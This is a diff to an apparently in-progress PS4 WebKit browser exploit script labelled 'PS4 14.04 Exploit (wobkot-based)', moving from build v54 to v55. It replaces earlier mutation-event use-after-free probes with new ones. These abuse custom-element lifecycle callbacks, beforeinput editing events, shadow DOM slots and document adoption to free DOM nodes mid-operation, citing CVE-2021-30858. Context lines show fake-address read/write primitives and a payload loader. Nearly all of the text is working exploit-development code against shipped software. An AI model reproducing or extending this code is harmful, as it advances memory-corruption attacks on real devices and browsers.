@@ -443,29 +443,60 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- DEEP DOM UAF: contentEditable, NodeIterator, Selection (v54) ---
-    // v53: basic mutation event patterns all handled safely by WebKit.
-    // Need to target DEEPER internals: editing commands, iterators, selection.
-    // CVE-2021-30858 class: execCommand + contentEditable + mutation events.
+    // --- CUSTOM ELEMENTS + BEFOREINPUT UAF (v55) ---
+    // v54: ShadowDOM=true, customElements=object, beforeinput=true!
+    // Custom Element lifecycle callbacks (disconnectedCallback, connectedCallback)
+    // go through DIFFERENT code paths than DOMNodeRemoved.
+    // beforeinput fires BEFORE editing — exact CVE-2021-30858 vector.
 
-    // === Feature probe ===
-    logger.info('=== Feature probe ===');
-    logger.info('contentEditable=' + ('contentEditable' in document.createElement('div')));
-    logger.info('execCommand=' + (typeof document.execCommand));
-    logger.info('getSelection=' + (typeof window.getSelection));
-    logger.info('NodeIterator=' + (typeof document.createNodeIterator));
-    logger.info('createRange=' + (typeof document.createRange));
-    try { var sh = document.createElement('div').attachShadow({mode:'open'}); logger.info('ShadowDOM=true'); } catch(e) { logger.info('ShadowDOM=false'); }
-    try { logger.info('customElements=' + (typeof customElements)); } catch(e) { logger.info('customElements=false'); }
-    logger.info('InputEvent=' + (typeof InputEvent));
-    logger.info('beforeinput=' + ('onbeforeinput' in document.createElement('div')));
+    // === Test 1: Custom Element disconnectedCallback UAF ===
+    logger.info('=== Test 1: CE disconnectedCallback ===');
+    (function() {
+      var ceCount = 0;
+      var evilClass = function() {};
+      try {
+        evilClass = class extends HTMLElement {
+          disconnectedCallback() {
+            ceCount++;
+            if (ceCount > 1) return;
+            logger.info('CE: disconnectedCallback #' + ceCount);
+            var p = this.parentNode;
+            if (p) {
+              logger.info('CE: clearing parent innerHTML');
+              p.innerHTML = '';
+            }
+          }
+        };
+        customElements.define('evil-one', evilClass);
 
-    // === Test 1: execCommand in contentEditable during DOMNodeRemoved ===
-    logger.info('=== Test 1: execCommand + mutation ===');
+        var container = document.createElement('div');
+        for (var i = 0; i < 10; i++) {
+          var el = document.createElement('evil-one');
+          el.textContent = 'CE' + i;
+          container.appendChild(el);
+        }
+        document.body.appendChild(container);
+        logger.info('CE: children=' + container.childNodes.length);
+
+        try {
+          container.removeChild(container.firstChild);
+          logger.info('CE: removeChild OK, children=' + container.childNodes.length);
+        } catch(e) {
+          logger.info('CE: removeChild err: ' + e.message);
+        }
+
+        try { document.body.removeChild(container); } catch(e) {}
+      } catch(e) {
+        logger.info('CE test1 err: ' + e.message);
+      }
+    })();
+
+    // === Test 2: beforeinput + DOM modification (CVE-2021-30858 vector) ===
+    logger.info('=== Test 2: beforeinput + DOM mod ===');
     (function() {
       var div = document.createElement('div');
       div.contentEditable = 'true';
-      div.innerHTML = '<p id="p1">para1</p><p id="p2">para2</p><p id="p3">para3</p>';
+      div.innerHTML = '<p id="bi1">first paragraph</p><p id="bi2">second paragraph</p><p id="bi3">third paragraph</p>';
       document.body.appendChild(div);
       div.focus();
 
@@ -475,36 +506,32 @@ var arw = {
       sel.removeAllRanges();
       sel.addRange(r);
 
-      var execTriggered = false;
-      div.addEventListener('DOMNodeRemoved', function(evt) {
-        if (execTriggered) return;
-        execTriggered = true;
-        logger.info('exec: DOMNodeRemoved target=' + evt.target.nodeName + ' text=' + (evt.target.textContent||'').substring(0,20));
-        try {
-          div.innerHTML = '<p>REPLACED</p>';
-          logger.info('exec: innerHTML replaced during execCommand');
-        } catch(e) {
-          logger.info('exec: innerHTML err: ' + e.message);
-        }
+      var biTriggered = false;
+      div.addEventListener('beforeinput', function(evt) {
+        if (biTriggered) return;
+        biTriggered = true;
+        logger.info('beforeinput: type=' + evt.inputType + ' cancelable=' + evt.cancelable);
+        logger.info('beforeinput: target ranges=' + (evt.getTargetRanges ? evt.getTargetRanges().length : 'N/A'));
+        div.innerHTML = '<p>REPLACED_BEFORE_INPUT</p>';
+        logger.info('beforeinput: innerHTML replaced, NOT cancelling');
       });
 
       try {
         document.execCommand('delete');
-        logger.info('exec: delete returned OK');
-        logger.info('exec: div.innerHTML=' + div.innerHTML.substring(0,100));
+        logger.info('bi: delete OK innerHTML=' + div.innerHTML.substring(0,100));
       } catch(e) {
-        logger.info('exec: delete err: ' + e.message);
+        logger.info('bi: delete err: ' + e.message);
       }
 
       try { document.body.removeChild(div); } catch(e) {}
     })();
 
-    // === Test 2: execCommand insertHTML + mutation ===
-    logger.info('=== Test 2: insertHTML + mutation ===');
+    // === Test 3: beforeinput insertText + replace DOM ===
+    logger.info('=== Test 3: beforeinput insertText ===');
     (function() {
       var div = document.createElement('div');
       div.contentEditable = 'true';
-      div.innerHTML = '<b>bold1</b><i>italic1</i><u>under1</u>';
+      div.innerHTML = '<b>bold</b><i>italic</i><u>under</u>';
       document.body.appendChild(div);
       div.focus();
 
@@ -514,256 +541,223 @@ var arw = {
       sel.removeAllRanges();
       sel.addRange(r);
 
-      var insHtmlTriggered = 0;
-      div.addEventListener('DOMNodeRemoved', function(evt) {
-        insHtmlTriggered++;
-        if (insHtmlTriggered > 3) return;
-        logger.info('insHTML: removed #' + insHtmlTriggered + ' ' + evt.target.nodeName);
-        if (insHtmlTriggered === 1) {
-          try {
-            while (div.firstChild) div.removeChild(div.firstChild);
-            logger.info('insHTML: cleared div during insertHTML');
-          } catch(e) {
-            logger.info('insHTML clear err: ' + e.message);
+      var bi3Count = 0;
+      div.addEventListener('beforeinput', function(evt) {
+        bi3Count++;
+        if (bi3Count > 1) return;
+        logger.info('bi3: type=' + evt.inputType);
+        while (div.firstChild) div.removeChild(div.firstChild);
+        var newP = document.createElement('p');
+        newP.textContent = 'INJECTED';
+        div.appendChild(newP);
+        logger.info('bi3: replaced content before insertText');
+      });
+
+      try {
+        document.execCommand('insertText', false, 'HELLO');
+        logger.info('bi3: insertText OK innerHTML=' + div.innerHTML.substring(0,100));
+      } catch(e) {
+        logger.info('bi3: insertText err: ' + e.message);
+      }
+
+      try { document.body.removeChild(div); } catch(e) {}
+    })();
+
+    // === Test 4: CE connectedCallback during appendChild chain ===
+    logger.info('=== Test 4: CE connectedCallback ===');
+    (function() {
+      try {
+        var ccCount = 0;
+        customElements.define('evil-two', class extends HTMLElement {
+          connectedCallback() {
+            ccCount++;
+            if (ccCount > 1) return;
+            logger.info('CE connected #' + ccCount);
+            var p = this.parentNode;
+            if (p && p.childNodes.length > 1) {
+              logger.info('CE: removing sibling during connect');
+              try {
+                p.removeChild(p.lastChild);
+              } catch(e) {
+                logger.info('CE connect remove err: ' + e.message);
+              }
+            }
           }
+        });
+
+        var container = document.createElement('div');
+        container.innerHTML = '<span>existing1</span><span>existing2</span>';
+        document.body.appendChild(container);
+
+        var ce = document.createElement('evil-two');
+        ce.textContent = 'CE_INSERT';
+        container.insertBefore(ce, container.firstChild);
+        logger.info('CE connect: children=' + container.childNodes.length);
+        for (var ci = 0; ci < container.childNodes.length; ci++) {
+          logger.info('  child[' + ci + ']=' + container.childNodes[ci].textContent);
         }
-      });
 
-      try {
-        document.execCommand('insertHTML', false, '<span>INJECTED</span>');
-        logger.info('insHTML: returned OK, innerHTML=' + div.innerHTML.substring(0,100));
+        try { document.body.removeChild(container); } catch(e) {}
       } catch(e) {
-        logger.info('insHTML err: ' + e.message);
+        logger.info('CE test4 err: ' + e.message);
       }
-
-      try { document.body.removeChild(div); } catch(e) {}
     })();
 
-    // === Test 3: NodeIterator during mutation ===
-    logger.info('=== Test 3: NodeIterator + mutation ===');
+    // === Test 5: CE + Shadow DOM + slot redistribution ===
+    logger.info('=== Test 5: CE + Shadow DOM ===');
     (function() {
-      var container = document.createElement('div');
-      for (var i = 0; i < 30; i++) {
-        var p = document.createElement('p');
-        p.textContent = 'iter' + i;
-        container.appendChild(p);
-      }
-      document.body.appendChild(container);
-
-      var iter = document.createNodeIterator(container, NodeFilter.SHOW_ELEMENT);
-      iter.nextNode();
-      var n1 = iter.nextNode();
-      var n2 = iter.nextNode();
-      logger.info('iter at: ' + n2.textContent);
-
-      var iterTriggered = false;
-      n2.addEventListener('DOMNodeRemoved', function() {
-        if (iterTriggered) return;
-        iterTriggered = true;
-        logger.info('iter: clearing during removal of ' + n2.textContent);
-        container.innerHTML = '';
-      });
-
       try {
-        container.removeChild(n2);
-      } catch(e) {
-        logger.info('iter removeChild err: ' + e.message);
-      }
-
-      try {
-        var next1 = iter.nextNode();
-        logger.info('iter.next1=' + (next1 ? next1.textContent : 'null'));
-        var next2 = iter.nextNode();
-        logger.info('iter.next2=' + (next2 ? next2.textContent : 'null'));
-        var prev = iter.previousNode();
-        logger.info('iter.prev=' + (prev ? prev.textContent : 'null'));
-      } catch(e) {
-        logger.info('iter traverse err: ' + e.message);
-      }
-
-      try { document.body.removeChild(container); } catch(e) {}
-    })();
-
-    // === Test 4: Selection.modify on freed nodes ===
-    logger.info('=== Test 4: Selection + freed nodes ===');
-    (function() {
-      var div = document.createElement('div');
-      div.innerHTML = '<span id="sa">AAAA</span><span id="sb">BBBB</span><span id="sc">CCCC</span>';
-      document.body.appendChild(div);
-
-      var sel = window.getSelection();
-      var r = document.createRange();
-      var sa = div.querySelector('#sa');
-      var sb = div.querySelector('#sb');
-      r.setStart(sa.firstChild, 0);
-      r.setEnd(sb.firstChild, 4);
-      sel.removeAllRanges();
-      sel.addRange(r);
-
-      logger.info('sel before: ' + sel.toString());
-
-      sa.addEventListener('DOMNodeRemoved', function() {
-        logger.info('sel: clearing div during sa removal');
-        div.innerHTML = '';
-      });
-
-      try {
-        div.removeChild(sa);
-      } catch(e) {
-        logger.info('sel remove err: ' + e.message);
-      }
-
-      logger.info('sel after remove: type=' + sel.type + ' rangeCount=' + sel.rangeCount);
-      try {
-        logger.info('sel.toString=' + sel.toString());
-      } catch(e) {
-        logger.info('sel.toString err: ' + e.message);
-      }
-
-      try {
-        sel.modify('extend', 'forward', 'character');
-        logger.info('sel.modify OK');
-      } catch(e) {
-        logger.info('sel.modify err: ' + e.message);
-      }
-
-      try {
-        sel.collapseToStart();
-        logger.info('collapseToStart OK');
-      } catch(e) {
-        logger.info('collapseToStart err: ' + e.message);
-      }
-
-      try { document.body.removeChild(div); } catch(e) {}
-    })();
-
-    // === Test 5: Nested mutation events (3 levels deep) ===
-    logger.info('=== Test 5: nested mutations ===');
-    (function() {
-      var div = document.createElement('div');
-      var a = document.createElement('div'); a.id = 'a';
-      var b = document.createElement('div'); b.id = 'b';
-      var c = document.createElement('div'); c.id = 'c';
-      a.innerHTML = '<span>A1</span><span>A2</span>';
-      b.innerHTML = '<span>B1</span><span>B2</span>';
-      c.innerHTML = '<span>C1</span><span>C2</span>';
-      div.appendChild(a); div.appendChild(b); div.appendChild(c);
-      document.body.appendChild(div);
-
-      var depth = 0;
-      a.querySelector('span').addEventListener('DOMNodeRemoved', function() {
-        depth++;
-        logger.info('nested depth=' + depth + ' removing b.firstChild');
-        try { b.removeChild(b.firstChild); } catch(e) { logger.info('nested b err: ' + e.message); }
-      });
-
-      b.querySelector('span').addEventListener('DOMNodeRemoved', function() {
-        depth++;
-        logger.info('nested depth=' + depth + ' removing c.firstChild');
-        try { c.removeChild(c.firstChild); } catch(e) { logger.info('nested c err: ' + e.message); }
-      });
-
-      c.querySelector('span').addEventListener('DOMNodeRemoved', function() {
-        depth++;
-        logger.info('nested depth=' + depth + ' clearing div');
-        div.innerHTML = '';
-      });
-
-      try {
-        a.removeChild(a.firstChild);
-        logger.info('nested: final depth=' + depth);
-        logger.info('nested: div.children=' + div.childNodes.length);
-      } catch(e) {
-        logger.info('nested err: ' + e.message);
-      }
-
-      try { document.body.removeChild(div); } catch(e) {}
-    })();
-
-    // === Test 6: formatBlock during mutation ===
-    logger.info('=== Test 6: formatBlock + mutation ===');
-    (function() {
-      var div = document.createElement('div');
-      div.contentEditable = 'true';
-      div.innerHTML = 'line1<br>line2<br>line3<br>line4';
-      document.body.appendChild(div);
-      div.focus();
-
-      var sel = window.getSelection();
-      var r = document.createRange();
-      r.selectNodeContents(div);
-      sel.removeAllRanges();
-      sel.addRange(r);
-
-      var fmtCount = 0;
-      div.addEventListener('DOMNodeInserted', function(evt) {
-        fmtCount++;
-        if (fmtCount > 5) return;
-        logger.info('fmt: inserted ' + evt.target.nodeName + ' #' + fmtCount);
-        if (fmtCount === 1) {
-          try {
-            var extra = document.createElement('h2');
-            extra.textContent = 'INJECTED';
-            div.insertBefore(extra, div.firstChild);
-            logger.info('fmt: injected h2 during formatBlock');
-          } catch(e) {
-            logger.info('fmt inject err: ' + e.message);
+        customElements.define('shadow-host', class extends HTMLElement {
+          constructor() {
+            super();
+            this.attachShadow({mode: 'open'});
+            this.shadowRoot.innerHTML = '<div id="sr"><slot></slot></div>';
           }
-        }
-      });
+          disconnectedCallback() {
+            logger.info('shadow-host: disconnected');
+          }
+        });
 
-      try {
-        document.execCommand('formatBlock', false, '<h1>');
-        logger.info('formatBlock OK innerHTML=' + div.innerHTML.substring(0,150));
-      } catch(e) {
-        logger.info('formatBlock err: ' + e.message);
-      }
+        var host = document.createElement('shadow-host');
+        host.innerHTML = '<span slot="">light1</span><span slot="">light2</span>';
+        document.body.appendChild(host);
 
-      try { document.body.removeChild(div); } catch(e) {}
-    })();
+        logger.info('shadow: host.shadowRoot=' + (host.shadowRoot ? 'exists' : 'null'));
+        logger.info('shadow: slotted=' + host.shadowRoot.querySelector('slot').assignedNodes().length);
 
-    // === Test 7: undoManager / execCommand undo during mutation ===
-    logger.info('=== Test 7: undo during mutation ===');
-    (function() {
-      var div = document.createElement('div');
-      div.contentEditable = 'true';
-      div.innerHTML = '<p>original text here</p>';
-      document.body.appendChild(div);
-      div.focus();
+        host.addEventListener('DOMNodeRemoved', function(evt) {
+          logger.info('shadow: DOMNodeRemoved target=' + evt.target.nodeName);
+          host.innerHTML = '';
+          logger.info('shadow: cleared light DOM');
+        });
 
-      var sel = window.getSelection();
-      var r = document.createRange();
-      r.selectNodeContents(div.querySelector('p'));
-      sel.removeAllRanges();
-      sel.addRange(r);
-
-      document.execCommand('insertText', false, 'REPLACED');
-      logger.info('after insert: ' + div.innerHTML.substring(0,100));
-
-      var undoTriggered = false;
-      div.addEventListener('DOMNodeRemoved', function(evt) {
-        if (undoTriggered) return;
-        undoTriggered = true;
-        logger.info('undo: DOMNodeRemoved during undo, target=' + evt.target.nodeName);
         try {
-          div.innerHTML = '<p>HIJACKED</p>';
-          logger.info('undo: innerHTML replaced during undo');
+          host.removeChild(host.firstChild);
+          logger.info('shadow: removeChild OK, children=' + host.childNodes.length);
+          logger.info('shadow: slotted after=' + host.shadowRoot.querySelector('slot').assignedNodes().length);
         } catch(e) {
-          logger.info('undo: replace err: ' + e.message);
+          logger.info('shadow removeChild err: ' + e.message);
         }
+
+        try { document.body.removeChild(host); } catch(e) {}
+      } catch(e) {
+        logger.info('shadow test err: ' + e.message);
+      }
+    })();
+
+    // === Test 6: CE adoptedCallback during document move ===
+    logger.info('=== Test 6: CE adoptedCallback ===');
+    (function() {
+      try {
+        customElements.define('evil-adopt', class extends HTMLElement {
+          adoptedCallback(oldDoc, newDoc) {
+            logger.info('CE adopted: from ' + (oldDoc ? oldDoc.title : 'null'));
+            var p = this.parentNode;
+            if (p) {
+              p.innerHTML = '';
+              logger.info('CE adopted: cleared parent');
+            }
+          }
+          disconnectedCallback() {
+            logger.info('CE adopt-disconnect');
+          }
+        });
+
+        var container = document.createElement('div');
+        var ce = document.createElement('evil-adopt');
+        ce.textContent = 'ADOPT_ME';
+        container.appendChild(ce);
+        container.appendChild(document.createElement('span'));
+        document.body.appendChild(container);
+
+        var newDoc = document.implementation.createHTMLDocument('target');
+        try {
+          newDoc.body.appendChild(document.adoptNode(container));
+          logger.info('adopt: moved OK, container.children=' + container.childNodes.length);
+          logger.info('adopt: container.ownerDocument=' + container.ownerDocument.title);
+        } catch(e) {
+          logger.info('adopt err: ' + e.message);
+        }
+      } catch(e) {
+        logger.info('CE adopt err: ' + e.message);
+      }
+    })();
+
+    // === Test 7: beforeinput getTargetRanges + modify ===
+    logger.info('=== Test 7: targetRanges + modify ===');
+    (function() {
+      var div = document.createElement('div');
+      div.contentEditable = 'true';
+      div.innerHTML = '<p>AAAA</p><p>BBBB</p><p>CCCC</p><p>DDDD</p>';
+      document.body.appendChild(div);
+      div.focus();
+
+      var sel = window.getSelection();
+      var r = document.createRange();
+      r.setStart(div.querySelector('p').firstChild, 0);
+      r.setEnd(div.querySelectorAll('p')[2].firstChild, 4);
+      sel.removeAllRanges();
+      sel.addRange(r);
+
+      var trTriggered = false;
+      div.addEventListener('beforeinput', function(evt) {
+        if (trTriggered) return;
+        trTriggered = true;
+        var ranges = evt.getTargetRanges ? evt.getTargetRanges() : [];
+        logger.info('tr: targetRanges=' + ranges.length);
+        for (var ri = 0; ri < ranges.length; ri++) {
+          logger.info('  range[' + ri + ']: start=' + ranges[ri].startContainer.nodeName + ':' + ranges[ri].startOffset);
+          logger.info('  range[' + ri + ']: end=' + ranges[ri].endContainer.nodeName + ':' + ranges[ri].endOffset);
+        }
+        div.querySelectorAll('p')[1].remove();
+        div.querySelectorAll('p')[1].remove();
+        logger.info('tr: removed middle paragraphs, children=' + div.childNodes.length);
       });
 
       try {
-        document.execCommand('undo');
-        logger.info('undo OK innerHTML=' + div.innerHTML.substring(0,100));
+        document.execCommand('delete');
+        logger.info('tr: delete OK innerHTML=' + div.innerHTML.substring(0,100));
       } catch(e) {
-        logger.info('undo err: ' + e.message);
+        logger.info('tr: delete err: ' + e.message);
       }
 
       try { document.body.removeChild(div); } catch(e) {}
     })();
 
-    throw new Error('v54 deep DOM UAF test complete');
+    // === Test 8: Rapid CE connect/disconnect cycle ===
+    logger.info('=== Test 8: rapid CE cycle ===');
+    (function() {
+      try {
+        customElements.define('evil-rapid', class extends HTMLElement {
+          connectedCallback() {
+            if (this._moved) return;
+            this._moved = true;
+            var newDoc = document.implementation.createHTMLDocument('');
+            newDoc.body.appendChild(this);
+          }
+        });
+
+        var container = document.createElement('div');
+        document.body.appendChild(container);
+        var el = document.createElement('evil-rapid');
+        el.textContent = 'RAPID';
+
+        try {
+          container.appendChild(el);
+          logger.info('rapid: el.parentNode=' + (el.parentNode ? el.parentNode.nodeName : 'null'));
+          logger.info('rapid: el.ownerDocument=' + el.ownerDocument.title);
+          logger.info('rapid: container.children=' + container.childNodes.length);
+        } catch(e) {
+          logger.info('rapid err: ' + e.message);
+        }
+
+        try { document.body.removeChild(container); } catch(e) {}
+      } catch(e) {
+        logger.info('rapid test err: ' + e.message);
+      }
+    })();
+
+    throw new Error('v55 CE + beforeinput test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1784,7 +1778,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v54 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v55 ===');
 
   try {
     version.init();
